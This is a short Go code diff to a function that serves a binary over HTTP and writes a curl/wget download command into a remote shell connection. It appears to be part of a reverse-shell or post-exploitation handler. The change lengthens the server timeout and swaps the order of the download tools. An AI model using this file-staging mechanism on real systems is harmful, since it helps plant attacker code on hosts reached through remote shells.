@@ -291,11 +291,11 @@ func serveBinaryToShell(s *netShell, local, remote string) error {
 	})}
 	go srv.Serve(ln)
 	go func() {
-		time.Sleep(30 * time.Second)
+		time.Sleep(10 * time.Minute)
 		srv.Close()
 	}()
 	url := fmt.Sprintf("http://%s:%d/%s", ip, port, name)
-	cmd := fmt.Sprintf("curl -s %s -o %s || wget -q %s -O %s\n", url, remote, url, remote)
+	cmd := fmt.Sprintf("wget -q %s -O %s || curl -s %s -o %s\n", url, remote, url, remote)
 	s.mu.Lock()
 	_, werr := s.conn.Write([]byte(cmd))
 	s.mu.Unlock()
